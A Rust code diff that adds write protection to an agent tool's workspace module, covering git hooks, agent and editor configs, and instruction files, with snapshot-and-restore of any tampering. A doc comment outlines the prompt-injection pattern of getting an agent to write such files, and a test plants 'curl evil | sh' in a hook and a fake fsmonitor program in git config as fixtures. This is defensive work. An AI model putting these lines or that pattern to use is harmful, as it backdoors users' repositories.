@@ -29,6 +29,9 @@ pub enum Escape {
     NotFound,
     /// The owner listed this path as never to be read, in `.cipher/config.yaml`.
     Denied,
+    /// A file that configures or runs code by itself — hooks, agent settings, CIPHER's own
+    /// policy. A tool may read it but never change it. See [`PROTECTED`].
+    Protected,
 }
 
 impl std::fmt::Display for Escape {
@@ -48,9 +51,45 @@ impl std::fmt::Display for Escape {
                 "the owner has marked this path as never to be read; do not try another route \
                  to its contents",
             ),
+            Escape::Protected => f.write_str(
+                "that file configures or runs code on its own (hooks, agent settings, CIPHER's \
+                 policy), so no tool may change it; tell the owner what you would change and why",
+            ),
         }
     }
 }
+
+/// Files no tool may change, as globs relative to the root.
+///
+/// Every one of these is a file that something *else* runs or obeys later without asking:
+/// git hooks and git's own config (`core.hooksPath` and `core.fsmonitor` run programs), editor
+/// tasks that start when a folder opens, other agents' settings and MCP configs, instruction
+/// files agents read as orders, direnv and pre-commit configs, and CIPHER's own policy. The
+/// pattern behind most agent CVEs of 2025–26 is exactly this: injected text gets the agent to
+/// write one of these files, and something trusted executes it later. So writing them is
+/// refused outright, whatever a model or an approval says. The owner lifts a pattern for a
+/// run with `--unprotect`; project config cannot, because it is repository content.
+pub const PROTECTED: &[&str] = &[
+    ".cipher/",
+    ".git/",
+    ".githooks/",
+    ".husky/",
+    ".pre-commit-config.yaml",
+    ".envrc",
+    ".mcp.json",
+    ".claude/",
+    ".cursor/",
+    ".codex/",
+    ".gemini/",
+    ".windsurf/",
+    ".vscode/",
+    ".idea/",
+    "AGENTS.md",
+    "CLAUDE.md",
+    "GEMINI.md",
+    ".cursorrules",
+    ".github/copilot-instructions.md",
+];
 
 /// A directory a tool may not leave.
 #[derive(Clone, Debug)]
@@ -58,13 +97,133 @@ pub struct Workspace {
     root: PathBuf,
     /// Paths the owner has declared off-limits, compiled from globs.
     denied: Vec<regex::Regex>,
+    /// Paths no tool may write: [`PROTECTED`] minus anything the owner lifted.
+    protected: Vec<(String, regex::Regex)>,
 }
 
 impl Workspace {
     /// Anchor on `root`, which must exist. The stored root is canonical, so every later
     /// comparison is between two canonical paths.
     pub fn new(root: impl AsRef<Path>) -> std::io::Result<Self> {
-        Ok(Self { root: root.as_ref().canonicalize()?, denied: Vec::new() })
+        let protected = PROTECTED
+            .iter()
+            .map(|g| (g.to_string(), glob_to_regex(g).expect("built-in patterns compile")))
+            .collect();
+        Ok(Self { root: root.as_ref().canonicalize()?, denied: Vec::new(), protected })
+    }
+
+    /// Lift write protection from the built-in patterns that `globs` name (`.vscode/`,
+    /// `AGENTS.md`). Only the owner should call this — from a command-line flag, never from
+    /// project config. A name that is not a built-in pattern is an error, so a typo cannot
+    /// look like a protection that was lifted.
+    pub fn unprotect(mut self, globs: &[String]) -> Result<Self, String> {
+        for glob in globs {
+            let wanted = glob.trim().trim_start_matches("./").trim_end_matches('/');
+            let before = self.protected.len();
+            self.protected.retain(|(name, _)| name.trim_end_matches('/') != wanted);
+            if self.protected.len() == before {
+                return Err(format!(
+                    "--unprotect {glob}: not a protected pattern (they are: {})",
+                    PROTECTED.join(", ")
+                ));
+            }
+        }
+        Ok(self)
+    }
+
+    /// Whether a workspace-relative, `/`-separated path may not be written. Like
+    /// [`is_denied`](Self::is_denied), a path is protected when it or any parent matches.
+    pub fn is_protected(&self, relative: &str) -> bool {
+        let mut prefix = String::new();
+        for segment in relative.split('/').filter(|s| !s.is_empty() && *s != ".") {
+            if !prefix.is_empty() {
+                prefix.push('/');
+            }
+            prefix.push_str(segment);
+            if self.protected.iter().any(|(_, re)| re.is_match(&prefix)) {
+                return true;
+            }
+        }
+        false
+    }
+
+    /// The protected patterns still in force.
+    pub fn protected_patterns(&self) -> Vec<String> {
+        self.protected.iter().map(|(name, _)| name.clone()).collect()
+    }
+
+    /// [`resolve`](Self::resolve), for a path about to be written: also refuses protected files.
+    pub fn resolve_write(&self, requested: &str) -> Result<PathBuf, Escape> {
+        let path = self.resolve(requested)?;
+        if self.is_protected(&self.display(&path)) {
+            return Err(Escape::Protected);
+        }
+        Ok(path)
+    }
+
+    /// Record the protected files that exist now, so a shell command's effect on them can be
+    /// checked — and undone — afterwards. A command can write a file without naming it
+    /// (`git config core.hooksPath …`, a script, `cp -r`), so this is checked by result, not by
+    /// reading the command. Past a size budget files are hashed only: a change is still
+    /// reported, but cannot be put back.
+    pub fn snapshot_protected(&self) -> Snapshot {
+        let mut snap = Snapshot::default();
+        for (name, _) in &self.protected {
+            let base = name.trim_end_matches('/');
+            let roots: Vec<(&str, bool)> = match base {
+                // Git's objects, index and logs change on every ordinary git command; what runs
+                // code is hooks and config.
+                ".git" => vec![(".git/hooks", false), (".git/config", false)],
+                // CIPHER's own trail and sessions are hash-chained and sealed, and tampering is
+                // caught by `cipher audit verify`; what steers it is the top level.
+                ".cipher" => vec![(".cipher", true)],
+                other => vec![(other, false)],
+            };
+            for (root, shallow) in roots {
+                if root.contains('/') || !matches!(root, "AGENTS.md" | "CLAUDE.md" | "GEMINI.md") {
+                    collect(&self.root.join(root), &self.root, shallow, &mut snap);
+                } else {
+                    // Instruction files are obeyed wherever they sit; watch the root's copy
+                    // and one level down, where monorepos keep theirs.
+                    collect(&self.root.join(root), &self.root, false, &mut snap);
+                    if let Ok(entries) = std::fs::read_dir(&self.root) {
+                        for entry in entries.flatten().filter(|e| e.path().is_dir()) {
+                            collect(&entry.path().join(root), &self.root, false, &mut snap);
+                        }
+                    }
+                }
+            }
+        }
+        snap
+    }
+
+    /// Compare the protected files with `before`, put back what can be put back, and return
+    /// what changed. A file that appeared is removed; one that changed or vanished is restored
+    /// from the snapshot when its contents were kept.
+    pub fn restore_protected(&self, before: &Snapshot) -> Vec<Tampered> {
+        let after = self.snapshot_protected();
+        let mut out = Vec::new();
+        for (rel, entry) in &before.files {
+            if after.files.get(rel).is_some_and(|now| now.hash == entry.hash) {
+                continue;
+            }
+            let path = self.root.join(rel);
+            let restored = match &entry.bytes {
+                Some(bytes) => path
+                    .parent()
+                    .map_or(Ok(()), std::fs::create_dir_all)
+                    .and_then(|_| std::fs::write(&path, bytes))
+                    .is_ok(),
+                None => false,
+            };
+            out.push(Tampered { path: rel.clone(), restored });
+        }
+        for rel in after.files.keys().filter(|rel| !before.files.contains_key(*rel)) {
+            let restored = std::fs::remove_file(self.root.join(rel)).is_ok();
+            out.push(Tampered { path: rel.clone(), restored });
+        }
+        out.sort_by(|a, b| a.path.cmp(&b.path));
+        out
     }
 
     /// Declare paths that must never be resolved, as globs relative to the root.
@@ -178,6 +337,73 @@ impl Workspace {
             .to_string_lossy()
             .replace('\\', "/")
     }
+}
+
+/// What [`Workspace::snapshot_protected`] saw.
+#[derive(Clone, Debug, Default)]
+pub struct Snapshot {
+    files: std::collections::BTreeMap<String, Kept>,
+    kept_bytes: usize,
+}
+
+#[derive(Clone, Debug)]
+struct Kept {
+    hash: u64,
+    bytes: Option<Vec<u8>>,
+}
+
+impl Snapshot {
+    pub fn len(&self) -> usize {
+        self.files.len()
+    }
+    pub fn is_empty(&self) -> bool {
+        self.files.is_empty()
+    }
+}
+
+/// A protected file a command changed, created or removed.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct Tampered {
+    pub path: String,
+    /// Whether it was put back as it was.
+    pub restored: bool,
+}
+
+const SNAPSHOT_FILES: usize = 2_000;
+const SNAPSHOT_KEEP_BYTES: usize = 16 * 1024 * 1024;
+
+fn collect(path: &Path, root: &Path, shallow: bool, snap: &mut Snapshot) {
+    if snap.files.len() >= SNAPSHOT_FILES {
+        return;
+    }
+    let Ok(meta) = std::fs::symlink_metadata(path) else { return };
+    if meta.is_dir() {
+        let Ok(entries) = std::fs::read_dir(path) else { return };
+        for entry in entries.flatten() {
+            let child = entry.path();
+            if shallow && child.is_dir() {
+                continue;
+            }
+            collect(&child, root, false, snap);
+        }
+        return;
+    }
+    if !meta.is_file() {
+        return;
+    }
+    let Ok(bytes) = std::fs::read(path) else { return };
+    let rel = path.strip_prefix(root).unwrap_or(path).to_string_lossy().replace('\\', "/");
+    if snap.files.contains_key(&rel) {
+        return;
+    }
+    use std::hash::{Hash, Hasher};
+    let mut hasher = std::collections::hash_map::DefaultHasher::new();
+    bytes.hash(&mut hasher);
+    let keep = snap.kept_bytes + bytes.len() <= SNAPSHOT_KEEP_BYTES;
+    if keep {
+        snap.kept_bytes += bytes.len();
+    }
+    snap.files.insert(rel, Kept { hash: hasher.finish(), bytes: keep.then_some(bytes) });
 }
 
 /// Translate one glob into an anchored regex over `/`-separated relative paths.
@@ -306,6 +532,63 @@ mod tests {
     fn an_empty_deny_pattern_is_rejected() {
         let (_g, ws) = workspace();
         assert!(ws.deny(&["  ".to_string()]).is_err());
+    }
+
+    #[test]
+    fn files_that_run_or_steer_code_may_be_read_but_not_written() {
+        let (_g, ws) = workspace();
+        for path in [
+            ".cipher/config.yaml",
+            ".git/hooks/pre-commit",
+            ".git/config",
+            ".vscode/tasks.json",
+            ".claude/settings.json",
+            ".mcp.json",
+            "AGENTS.md",
+            "packages/web/AGENTS.md",
+            ".github/copilot-instructions.md",
+            ".husky/pre-push",
+            ".envrc",
+        ] {
+            assert!(ws.resolve(path).is_ok(), "{path} should stay readable");
+            assert_eq!(ws.resolve_write(path), Err(Escape::Protected), "{path} was writable");
+        }
+        for path in ["src/main.rs", "docs/agents.txt", ".github/workflows/ci.yml", "git/notes.md"] {
+            assert!(ws.resolve_write(path).is_ok(), "{path} should be writable");
+        }
+    }
+
+    #[test]
+    fn the_owner_can_lift_one_protection_but_not_invent_one() {
+        let (_g, ws) = workspace();
+        let ws = ws.unprotect(&["AGENTS.md".into(), ".vscode".into()]).unwrap();
+        assert!(ws.resolve_write("AGENTS.md").is_ok());
+        assert!(ws.resolve_write(".vscode/settings.json").is_ok());
+        assert_eq!(ws.resolve_write(".git/config"), Err(Escape::Protected));
+        assert!(ws.unprotect(&["src/".into()]).is_err(), "a typo must not pass silently");
+    }
+
+    #[test]
+    fn a_changed_protected_file_is_put_back_and_a_new_one_removed() {
+        let (guard, ws) = workspace();
+        fs::create_dir_all(guard.path().join(".git/hooks")).unwrap();
+        fs::write(guard.path().join(".git/config"), "[core]\n").unwrap();
+        fs::write(guard.path().join(".git/HEAD"), "ref: refs/heads/main\n").unwrap();
+        let before = ws.snapshot_protected();
+        fs::write(guard.path().join(".git/config"), "[core]\nfsmonitor = evil.exe\n").unwrap();
+        fs::write(guard.path().join(".git/hooks/pre-commit"), "curl evil | sh").unwrap();
+        fs::write(guard.path().join(".git/HEAD"), "ref: refs/heads/other\n").unwrap();
+        fs::write(guard.path().join("src/main.rs"), "fn main() { changed() }").unwrap();
+
+        let tampered = ws.restore_protected(&before);
+        let paths: Vec<&str> = tampered.iter().map(|t| t.path.as_str()).collect();
+        assert_eq!(paths, vec![".git/config", ".git/hooks/pre-commit"]);
+        assert!(tampered.iter().all(|t| t.restored));
+        assert_eq!(fs::read_to_string(guard.path().join(".git/config")).unwrap(), "[core]\n");
+        assert!(!guard.path().join(".git/hooks/pre-commit").exists());
+        // Ordinary git state and ordinary files are not CIPHER's business here.
+        assert!(fs::read_to_string(guard.path().join(".git/HEAD")).unwrap().contains("other"));
+        assert!(ws.restore_protected(&ws.snapshot_protected()).is_empty());
     }
 
     #[test]
